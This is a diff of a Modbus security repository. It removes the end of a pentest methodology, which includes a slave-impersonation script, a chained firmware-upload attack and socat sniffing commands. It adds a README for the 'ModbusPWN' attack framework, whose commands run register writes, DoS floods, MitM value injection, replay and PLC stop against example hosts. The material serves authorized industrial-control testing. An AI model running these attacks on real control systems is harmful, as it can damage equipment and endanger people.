-#### TC-7.1  Slave Impersonation
-- **Objective**: Impersonate the target device to the legitimate master
-- **Tools**: `pymodbus` (server mode), custom script
-- **Steps**:
-  1. Configure pymodbus as a Modbus slave with target's UID
-  2. Disconnect real device, connect attacker
-  3. Serve manipulated register values to WinTrac
-  4. Capture any writes WinTrac sends (credential disclosure, tokens)
-- **Script**:
-```python
-#!/usr/bin/env python3 -I
-"""Modbus RTU slave impersonator with logging."""
-from pymodbus.server import StartSerialServer
-from pymodbus.datastore import (
-    ModbusSequentialDataBlock,
-    ModbusSlaveContext,
-    ModbusServerContext,
-)
-
-# Pre-populate with values from real device (Phase 1 dump)
-store = ModbusSlaveContext(
-    di=ModbusSequentialDataBlock(0, [0]*65536),
-    co=ModbusSequentialDataBlock(0, [0]*65536),
-    hr=ModbusSequentialDataBlock(0, [0]*65536),  # Load from register_dump.csv
-    ir=ModbusSequentialDataBlock(0, [0]*65536),
-)
-context = ModbusServerContext(slaves={1: store}, single=False)
-
-# Custom request handler for logging
-class LoggingHandler:
-    def __call__(self, request):
-        print(f"[CAPTURED] FC={request.function_code} "
-              f"Addr={getattr(request, 'address', 'N/A')} "
-              f"Data={request.encode().hex()}")
-
-StartSerialServer(
-    context=context,
-    port='/dev/ttyUSB0',
-    baudrate=19200,
-    parity='N',
-    stopbits=1,
-    bytesize=8,
-)
-```
-- **Impact**: Data manipulation, credential capture from master
-
-#### TC-7.2  Parameter Persistence Attack
-- **Objective**: Determine if written values survive power cycle / reboot
-- **Steps**:
-  1. Write distinct marker values to discovered writable registers
-  2. Power cycle the device
-  3. Read registers to check which values persisted
-  4. Identify: RAM-only registers vs NVM/EEPROM-backed registers
-  5. Test for EEPROM write wear (rapid repeated writes to NVM registers)
-- **Impact**: Persistent configuration tampering, EEPROM wear-out (DoS)
-
-#### TC-7.3  Chained Attack — Service Mode Escalation
-- **Objective**: Chain findings to achieve maximum impact
-- **Example chain**:
-  1. Enumerate UIDs → find target (Phase 0)
-  2. Dump registers → identify service-mode flag register (Phase 1)
-  3. Write service-mode flag → enable advanced FCs (Phase 2/3)
-  4. Use advanced FCs to upload modified firmware (Phase 3)
-  5. Firmware executes attacker code (Phase 6)
-- **Document each step, pre-requisites, and feasibility**
-
----
-
-## 4  Capture & Logging Infrastructure
-
-### 4.1  Full Bus Capture with socat + Wireshark
+## 🚀 Quick Start
 
 ```bash
-# Create virtual serial pair for Wireshark tap
-socat -d -d \
-  /dev/ttyUSB0,raw,echo=0,b19200,cs8 \
-  PTY,raw,echo=0,link=/tmp/modbus_tap
+# Clone
+git clone https://github.com/Shadow7726/Modbus-Pentest-Toolkit.git
+cd Modbus-Pentest-Toolkit
 
-# In another terminal — hex dump + timestamp
-socat -x -v \
-  /dev/ttyUSB0,raw,echo=0,b19200 \
-  /dev/ttyUSB1,raw,echo=0,b19200 \
-  2>&1 | ts '[%Y-%m-%d %H:%M:%S%.S]' | tee captures/modbus_session_$(date +%s).log
+# Install dependencies
+cd "Modbus Pentest Scripts"
+pip install -r requirements.txt
+
+# Launch the framework
+python3 modbuspwn.py
+
+# Or run individual modules
+python3 01_scanner.py --tcp 192.168.1.0/24
 ```
 
-### 4.2  Logic Analyzer Capture
+> **Serial users:** Add yourself to the `dialout` group for port access:
+> ```bash
+> sudo usermod -aG dialout $USER && newgrp dialout
+> ```
+
+<br/>
+
+## 📚 Documentation
+
+<table>
+<tr>
+<td align="center" width="25%">
+<a href="MODBUS.md">
+<img src="https://img.shields.io/badge/📖-Protocol_Reference-2ea043?style=for-the-badge" alt="Protocol Reference"/>
+</a>
+<br/><br/>
+<b><a href="MODBUS.md">MODBUS.md</a></b>
+<br/>
+<sub>Complete protocol reference from zero knowledge to frame-level CRC calculation. Architecture, data model, function codes, and security analysis.</sub>
+</td>
+<td align="center" width="25%">
+<a href="modbus-vulnerabilities-cve-reference.md">
+<img src="https://img.shields.io/badge/🔓-CVE_Database-dc3545?style=for-the-badge" alt="CVE Database"/>
+</a>
+<br/><br/>
+<b><a href="modbus-vulnerabilities-cve-reference.md">Vulnerabilities & CVEs</a></b>
+<br/>
+<sub>30+ CVEs, 10 protocol design flaws, MITRE ATT&CK ICS mappings, malware profiles (Industroyer, TRITON, PIPEDREAM, FrostyGoop).</sub>
+</td>
+<td align="center" width="25%">
+<a href="modbus-pentest-tools-reference.md">
+<img src="https://img.shields.io/badge/🛠️-Tools_Reference-58a6ff?style=for-the-badge" alt="Tools Reference"/>
+</a>
+<br/><br/>
+<b><a href="modbus-pentest-tools-reference.md">Tools Reference</a></b>
+<br/>
+<sub>19-section guide covering pymodbus, Metasploit, Nmap, Scapy, boofuzz, Wireshark, hardware tools, serial config, and simulation.</sub>
+</td>
+<td align="center" width="25%">
+<a href="modbus-rtu-serial-pentest.md">
+<img src="https://img.shields.io/badge/📋-Pentest_Plan-e3b341?style=for-the-badge" alt="Pentest Plan"/>
+</a>
+<br/><br/>
+<b><a href="modbus-rtu-serial-pentest.md">Pentest Methodology</a></b>
+<br/>
+<sub>7-phase pentest plan with 25+ test cases, ready-to-run scripts, and reporting template for professional assessments.</sub>
+</td>
+</tr>
+</table>
+
+<br/>
+
+## ⚔️ ModbusPWN — Attack Framework
+
+Centralized terminal tool with **10 attack modules**. Every module works standalone via CLI or through the interactive menu.
+
 ```
-sigrok-cli -d fx2lafw -c samplerate=1000000 \
-  --channels D0=TX,D1=RX \
-  -P uart:baudrate=19200:parity=none:stopbits=1,modbus \
-  --protocol-decoder-saver modbus=decoded_modbus.txt \
-  -o capture.sr
+╔══════════════════════════════════════════════════════════╗
+║                 MODBUSPWN v1.0                           ║
+║          Modbus Protocol Pentest Framework                ║
+╚══════════════════════════════════════════════════════════╝
+
+  [1]  Scanning & Discovery        [6]  Denial of Service
+  [2]  Baud Rate Detection         [7]  Protocol Fuzzing
+  [3]  Information Gathering       [8]  Man-in-the-Middle
+  [4]  Register/Coil Read & Dump   [9]  Capture & Replay
+  [5]  Write Operations            [10] Known Exploits
 ```
 
----
+### Attack Modules
 
-## 5  Reporting Template
+| Module | Script | Capabilities | MITRE |
+|:-------|:-------|:-------------|:-----:|
+| **🔍 Scanner** | [`01_scanner.py`](Modbus%20Pentest%20Scripts/01_scanner.py) | TCP port scan, UID enumeration (1-247), FC17 Report Slave ID, MEI Device ID, broadcast probe | [T0846](https://attack.mitre.org/techniques/T0846/) |
+| **📡 Baudrate** | [`02_baudrate.py`](Modbus%20Pentest%20Scripts/02_baudrate.py) | Active detection (FC03 + CRC validation), passive ASCII scoring, frame detection | — |
+| **📊 Info Gather** | [`03_info_gather.py`](Modbus%20Pentest%20Scripts/03_info_gather.py) | FC enumeration (1-127), register mapping, diagnostics enum, device profiling | [T0802](https://attack.mitre.org/techniques/T0802/) |
+| **📖 Reader** | [`04_reader.py`](Modbus%20Pentest%20Scripts/04_reader.py) | Full 4-table dump to CSV, live monitor, differential snapshots | [T0801](https://attack.mitre.org/techniques/T0801/) |
+| **✏️ Writer** | [`05_writer.py`](Modbus%20Pentest%20Scripts/05_writer.py) | FC05/06/15/16/22/23, batch CSV write, bit flip, mass coil toggle | [T0855](https://attack.mitre.org/techniques/T0855/) |
+| **💥 DoS** | [`06_dos.py`](Modbus%20Pentest%20Scripts/06_dos.py) | Request flood, broadcast storm, malformed frames, conn exhaust, force listen-only | [T0814](https://attack.mitre.org/techniques/T0814/) |
+| **🧬 Fuzzer** | [`07_fuzzer.py`](Modbus%20Pentest%20Scripts/07_fuzzer.py) | 256 FC fuzz, boundary values, PDU length mutation, CRC manipulation | — |
+| **🕵️ MitM** | [`08_mitm.py`](Modbus%20Pentest%20Scripts/08_mitm.py) | TCP/serial proxy, register/coil value injection, selective packet drop | [T0830](https://attack.mitre.org/techniques/T0830/) |
+| **🔁 Replay** | [`09_replay.py`](Modbus%20Pentest%20Scripts/09_replay.py) | Capture TCP/RTU traffic, parse & display frames, replay with timing | [T0833](https://attack.mitre.org/techniques/T0833/) |
+| **💀 Exploit** | [`10_exploit.py`](Modbus%20Pentest%20Scripts/10_exploit.py) | Disable slave, clear diagnostics, PLC stop/run, setpoint attack, coil bomb, historian poisoning | [T0831](https://attack.mitre.org/techniques/T0831/) |
 
-For each test case, record:
+### Usage Examples
 
-| Field | Content |
-|-------|---------|
-| TC ID | TC-X.Y |
-| Date/Time | ISO 8601 |
-| Tester | Name |
-| Target | Device model, serial, firmware version |
-| Physical Setup | Port used, adapter, wiring diagram |
-| Serial Parameters | Baud, parity, stop, data bits |
-| Tool + Version | Exact tool and version used |
-| Raw Request (hex) | Full frame including CRC |
-| Raw Response (hex) | Full frame including CRC |
-| Decoded Request | FC, address, data, CRC status |
-| Decoded Response | FC, data / exception code, CRC status |
-| Observation | What happened (device behavior, response content) |
-| Severity | Critical / High / Medium / Low / Info |
-| CVSS v3.1 Vector | If applicable |
-| Impact | CIA triad impact + safety impact |
-| Recommendation | Mitigation / remediation |
-| Evidence | Log file reference, screenshot, capture file |
-
----
-
-## 6  Risk & Impact Matrix (Modbus RTU Specific)
-
-| Attack | Likelihood | Impact | Safety | Risk |
-|--------|-----------|--------|--------|------|
-| Unauthenticated register write | Very High | Critical | YES | **CRITICAL** |
-| Setpoint/threshold tampering | Very High | Critical | YES | **CRITICAL** |
-| Coil forcing (actuator control) | Very High | Critical | YES | **CRITICAL** |
-| Firmware upload without auth | High | Critical | YES | **CRITICAL** |
-| Force Listen Only (DoS) | High | High | YES | **HIGH** |
-| Bus flooding | High | High | Indirect | **HIGH** |
-| Replay attacks | Very High | High | YES | **HIGH** |
-| MitM sensor spoofing | Medium | Critical | YES | **HIGH** |
-| Data log extraction | Very High | Medium | No | **MEDIUM** |
-| Device identification disclosure | Very High | Low | No | **LOW** |
-| Register map disclosure | Very High | Low | No | **LOW** |
-
----
-
-## 7  Common Mitigations to Verify
-
-| Mitigation | Test | TC Reference |
-|------------|------|-------------|
-| Application-layer authentication | TC-2.1, TC-2.2 — attempt writes without auth |
-| Register write protection | TC-3.1 — boundary writes on safety-critical registers |
-| Function code whitelisting | TC-0.4 — vendor FC enumeration |
-| Input validation on register values | TC-3.1 — boundary value testing |
-| CRC validation | TC-5.3 — malformed CRC |
-| Frame length validation | TC-5.3 — oversized frames |
-| Rate limiting | TC-4.3 — bus flooding |
-| Bus monitoring / IDS | TC-3.4 — MitM without detection |
-| Firmware signature verification | TC-3.5 — modified firmware upload |
-| Physical port access control | TC-0.1 — port accessibility |
-| Serial encryption (TLS/DTLS wrapper) | All — plaintext traffic on bus |
-
----
-
-## 8  Metasploit Modules Reference
+<details>
+<summary><b>🔍 Scanning & Discovery</b></summary>
 
 ```bash
-# Search for Modbus-related modules
+# Scan a subnet for Modbus TCP devices
+python3 01_scanner.py --tcp 192.168.1.0/24
+
+# Enumerate Unit IDs on a known host
+python3 01_scanner.py --tcp 192.168.1.100 --uid-scan
+
+# RTU serial UID scan
+python3 01_scanner.py --rtu /dev/ttyUSB0 --baud 9600 --uid-scan
+```
+</details>
+
+<details>
+<summary><b>📡 Baud Rate Detection</b></summary>
+
+```bash
+# Active detection — sends FC03 at every baud/parity combo
+python3 02_baudrate.py /dev/ttyUSB0 --mode active
+
+# Passive detection — listens and scores traffic
+python3 02_baudrate.py /dev/ttyUSB0 --mode passive --timeout 30
+```
+</details>
+
+<details>
+<summary><b>📊 Full Enumeration</b></summary>
+
+```bash
+# Run all info gathering modules
+python3 03_info_gather.py --tcp 192.168.1.100 -u 1 --all
+
+# Dump all registers and coils to CSV
+python3 04_reader.py --tcp 192.168.1.100 -u 1 --dump-all
+
+# Monitor register changes in real time
+python3 04_reader.py --tcp 192.168.1.100 -u 1 --monitor --regs 0-100
+```
+</details>
+
+<details>
+<summary><b>💥 Attack Operations</b></summary>
+
+```bash
+# Write attack — modify holding registers
+python3 05_writer.py --tcp 192.168.1.100 -u 1 --write-reg 100 9999
+
+# DoS — flood test at 500 req/sec
+python3 06_dos.py --tcp 192.168.1.100 -u 1 --flood --rate 500
+
+# Fuzzing — test all function codes
+python3 07_fuzzer.py --tcp 192.168.1.100 -u 1 --all --rounds 200
+
+# MitM proxy with value injection
+python3 08_mitm.py --tcp-proxy --listen 5020 --target 192.168.1.100:502 --inject-reg 100:9999
+
+# Capture and replay
+python3 09_replay.py --tcp 192.168.1.100 --capture --duration 60 -o capture.json
+python3 09_replay.py --tcp 192.168.1.100 --replay capture.json
+
+# Non-destructive recon using exploit module
+python3 10_exploit.py --tcp 192.168.1.100 -u 1 --recon
+```
+</details>
+
+<details>
+<summary><b>🖥️ Centralized Menu (modbuspwn.py)</b></summary>
+
+```bash
+# Launch with TCP target
+python3 modbuspwn.py --tcp 192.168.1.100 -u 1
+
+# Launch with RTU serial target
+python3 modbuspwn.py --rtu /dev/ttyUSB0 --baud 9600 -u 1
+
+# Launch with serial-to-TCP bridge
+python3 modbuspwn.py --bridge /dev/ttyUSB0 --baud 9600 --bridge-port 5020
+```
+</details>
+
+<br/>
+
+## 📋 Pentest Workflow
+
+```
+ ┌────────────────────────────────────────────────────────────────┐
+ │                     MODBUS PENTEST FLOW                        │
+ ├────────────────────────────────────────────────────────────────┤
+ │                                                                │
+ │  Phase 1 ▸ RECONNAISSANCE                                     │
+ │  ├── 01_scanner.py    → Find devices, enumerate Unit IDs      │
+ │  ├── 02_baudrate.py   → Detect serial parameters (if RTU)     │
+ │  └── 03_info_gather   → FC enum, register map, device ID      │
+ │                                                                │
+ │  Phase 2 ▸ DATA EXTRACTION                                    │
+ │  ├── 04_reader.py     → Full register dump to CSV             │
+ │  └── 04_reader.py     → Monitor live values, diff snapshot    │
+ │                                                                │
+ │  Phase 3 ▸ VULNERABILITY ASSESSMENT                           │
+ │  ├── 07_fuzzer.py     → Find crashes, bad input handling      │
+ │  └── 10_exploit.py    → Check write access, diag access       │
+ │                                                                │
+ │  Phase 4 ▸ EXPLOITATION                                       │
+ │  ├── 05_writer.py     → Modify registers/coils                │
+ │  ├── 10_exploit.py    → Run exploit patterns                  │
+ │  └── 06_dos.py        → Stress test resilience                │
+ │                                                                │
+ │  Phase 5 ▸ ADVANCED                                           │
+ │  ├── 08_mitm.py       → Intercept and modify traffic          │
+ │  └── 09_replay.py     → Record and replay sessions            │
+ │                                                                │
+ └────────────────────────────────────────────────────────────────┘
+```
+
+<br/>
+
+## Vulnerability Database
+
+The [CVE reference](modbus-vulnerabilities-cve-reference.md) covers:
+
+| Category | Count | Highlights |
+|:---------|:-----:|:-----------|
+| Schneider Modicon CVEs | 10+ | RCE, auth bypass, DoS on M340/Quantum/Premium |
+| libmodbus CVEs | 5+ | Buffer overflows, heap OOB reads |
+| Other Vendor CVEs | 15+ | Wago, Rockwell, OpenPLC, Siemens |
+| Protocol Design Flaws | 10 | PV-01 through PV-10 (structural, unfixable) |
+| MITRE ATT&CK ICS | 15 | Mapped to framework techniques |
+| ICS Malware Profiles | 4 | Industroyer, TRITON, PIPEDREAM, FrostyGoop |
+| Remediation Items | 14 | Prioritized P1–P14 with owner assignments |
+
+<br/>
+
+## Why Modbus Has Zero Security
+
+<table>
+<tr>
+<td>
+
+| Security Property | Status |
+|:------------------|:------:|
+| Authentication | ❌ None |
+| Authorization | ❌ None |
+| Encryption | ❌ None |
+| Integrity | ⚠️ CRC only (error detection, not security) |
+| Replay Protection | ❌ None |
+| Session Management | ❌ None |
+
+</td>
+<td>
+
+> **Any device on the network or bus can read and write any register on any slave.**
+>
+> That's the fundamental vulnerability everything else builds on. The protocol was designed in 1979 for isolated serial networks — it was never meant to be secure, and bolting security on top is the only option.
+
+</td>
+</tr>
+</table>
+
+<br/>
+
+## Serial vs TCP — Know the Difference
+
+| | Modbus RTU (Serial) | Modbus TCP (Ethernet) |
+|:-|:-------------------|:----------------------|
+| **Physical** | RS-485 / RS-232 wire | Ethernet cable |
+| **Addressing** | Unit ID 1-247 on shared bus | IP:port + Unit ID |
+| **Has an IP?** | No — requires USB adapter | Yes (port 502) |
+| **Frame check** | CRC-16 (polynomial 0xA001) | TCP checksum |
+| **Pentest tools** | pymodbus serial, modpoll -m rtu | Nmap, Metasploit, Shodan |
+| **Bridge to TCP** | mbusd, socat, ser2net | N/A |
+
+<br/>
+
+## 📂 Repository Structure
+
+```
+Modbus-Pentest-Toolkit/
+│
+├── 📄 README.md                               ← You are here
+├── 📖 MODBUS.md                               ← Complete protocol reference
+├── 🔓 modbus-vulnerabilities-cve-reference.md  ← CVEs, ATT&CK, malware analysis
+├── 🛠️ modbus-pentest-tools-reference.md        ← 19-section tool deep dive
+├── 📋 modbus-rtu-serial-pentest.md             ← 7-phase pentest methodology
+├── 📡 modbus_baudrate_detect.py                ← Standalone baud rate detector
+│
+├── ⚔️ Modbus Pentest Scripts/                  ← ModbusPWN attack framework
+│   ├── modbuspwn.py                            ← Centralized menu-driven tool
+│   ├── 01_scanner.py → 10_exploit.py           ← 10 standalone attack modules
+│   ├── utils.py                                ← Shared utilities (CRC, frames)
+│   ├── requirements.txt                        ← Python dependencies
+│   └── README.md                               ← Scripts documentation
+│
+└── .github/
+    └── banner.svg                              ← Repository banner
+```
+
+<br/>
+
+## Installation
+
+<details>
+<summary><b>Prerequisites</b></summary>
+
+- Python 3.8+
+- pip
+- Linux recommended (Kali Linux ideal)
+- For serial (RTU): USB-to-RS485 adapter (`/dev/ttyUSB0`)
+
+</details>
+
+```bash
+# Clone
+git clone https://github.com/Shadow7726/Modbus-Pentest-Toolkit.git
+cd Modbus-Pentest-Toolkit
+
+# Install Python dependencies
+cd "Modbus Pentest Scripts"
+pip install -r requirements.txt
+
+# Serial port permissions (Linux)
+sudo usermod -aG dialout $USER
+
+# Launch
+python3 modbuspwn.py
+```
+
+<details>
+<summary><b>Full Kali Setup (all tools)</b></summary>
+
+```bash
+# Core Python libraries
+pip install pymodbus pyserial scapy cryptography
+
+# Modbus CLI tools
+sudo apt install -y nmap wireshark socat minicom picocom screen
+
+# Modpoll (standalone binary)
+wget https://www.modbusdriver.com/downloads/modpoll.tgz
+tar xzf modpoll.tgz && sudo cp modpoll/linux_x86-64/modpoll /usr/local/bin/
+
+# Serial-to-TCP bridge
+pip install mbusd
+# Or build from source: https://github.com/3cky/mbusd
+
+# Metasploit modules (pre-installed on Kali)
 msfconsole -q -x "search modbus; exit"
-
-# Key modules (adapt for serial — most are TCP, need socat bridge):
-# auxiliary/scanner/scada/modbusdetect
-# auxiliary/scanner/scada/modbus_findunitid
-# auxiliary/admin/scada/modbus_write
-
-# Bridge TCP Modbus tools to serial via socat:
-socat TCP-LISTEN:5020,reuseaddr,fork \
-  /dev/ttyUSB0,raw,echo=0,b19200,cs8,parenb=0,cstopb=0
-# Then point Metasploit at 127.0.0.1:5020
 ```
+</details>
+
+<br/>
+
+## References
+
+| Resource | Description |
+|:---------|:------------|
+| [Modbus Application Protocol V1.1b3](https://modbus.org/docs/Modbus_Application_Protocol_V1_1b3.pdf) | Official protocol specification |
+| [Modbus over Serial Line V1.02](https://modbus.org/docs/Modbus_over_serial_line_V1_02.pdf) | RTU/ASCII serial specification |
+| [MITRE ATT&CK for ICS](https://attack.mitre.org/techniques/ics/) | ICS technique framework |
+| [CISA ICS Advisories](https://www.cisa.gov/news-events/ics-advisories) | Vendor vulnerability advisories |
+| [NIST SP 800-82 Rev. 3](https://csrc.nist.gov/pubs/sp/800/82/r3/final) | Guide to ICS Security |
+
+<br/>
+
+## Legal Disclaimer
+
+> [!CAUTION]
+> This toolkit is intended **exclusively** for authorized security testing. Modbus controls physical processes — pumps, valves, motors, temperature controllers, power systems. **Unauthorized access can cause equipment damage, environmental harm, or endanger human life.**
+
+- ✅ Authorized penetration testing with **written permission**
+- ✅ Security research in **isolated lab environments**
+- ✅ CTF competitions and educational purposes
+- ✅ Defensive security assessment and hardening
+- ❌ Unauthorized access to any control system
+- ❌ Testing on production systems without explicit authorization
+
+Unauthorized access to control systems violates computer fraud laws in most jurisdictions.
+
+<br/>
+
+<div align="center">
 
 ---
 
-## 9  Quick-Reference Command Cheat Sheet
+Made with ☠️ for the ICS security community
 
-```bash
-# --- Enumeration ---
-modpoll -m rtu -a 1 -r 1 -c 10 -t 4 -b 19200 -p none /dev/ttyUSB0
-modbus read -s rtu -p /dev/ttyUSB0 -b 19200 -S 1 400001 10
+[![GitHub](https://img.shields.io/badge/GitHub-Shadow7726-181717?style=flat-square&logo=github)](https://github.com/Shadow7726)
+[![Stars](https://img.shields.io/github/stars/Shadow7726/Modbus-Pentest-Toolkit?style=flat-square&color=e3b341&logo=github)](https://github.com/Shadow7726/Modbus-Pentest-Toolkit/stargazers)
+[![Forks](https://img.shields.io/github/forks/Shadow7726/Modbus-Pentest-Toolkit?style=flat-square&color=58a6ff&logo=github)](https://github.com/Shadow7726/Modbus-Pentest-Toolkit/network/members)
 
-# --- Single register write ---
-modpoll -m rtu -a 1 -r 100 -t 4 -b 19200 -p none /dev/ttyUSB0 1234
-
-# --- Bus sniffing ---
-socat -x -v /dev/ttyUSB0,raw,b19200 /dev/ttyUSB1,raw,b19200 2>&1 | tee sniff.log
-
-# --- Baud rate detection ---
-python3 -I baudrate.py -p /dev/ttyUSB0
-
-# --- Raw hex send (with CRC appended manually) ---
-echo -ne '\x01\x03\x00\x00\x00\x0A\xC5\xCD' > /dev/ttyUSB0
-
-# --- Monitor with minicom ---
-minicom -D /dev/ttyUSB0 -b 19200 -8
-
-# --- TCP bridge for tools that only support Modbus TCP ---
-socat TCP-LISTEN:5020,fork /dev/ttyUSB0,raw,echo=0,b19200
-```
+</div>
